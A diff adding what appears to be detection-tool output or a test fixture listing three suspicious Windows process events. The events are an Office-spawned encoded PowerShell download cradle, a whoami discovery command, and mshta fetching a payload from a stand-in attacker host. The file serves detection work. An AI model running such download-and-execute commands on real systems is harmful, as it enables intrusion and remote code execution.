@@ -1,0 +1,19 @@
+﻿Suspicious events: 3
+------------------------------------------------------------
+Time: 2026-12-12 08:12:44.501  Host: WIN-WS01  User: CONTOSO\chandra
+Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+Parent: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+Command: powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi
+Reasons: ENCODED_POWERSHELL, OFFICE_SPAWNS_SHELL
+------------------------------------------------------------
+Time: 2026-12-12 08:13:02.900  Host: WIN-WS01  User: CONTOSO\chandra
+Image: C:\Windows\System32\whoami.exe
+Parent: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+Command: whoami
+Reasons: DISCOVERY_COMMAND
+------------------------------------------------------------
+Time: 2026-12-12 08:20:15.010  Host: WIN-WS01  User: CONTOSO\chandra
+Image: C:\Windows\System32\mshta.exe
+Parent: C:\Windows\explorer.exe
+Command: mshta.exe http://malicious.example/payload.hta
+Reasons: LOLBIN_EXECUTION
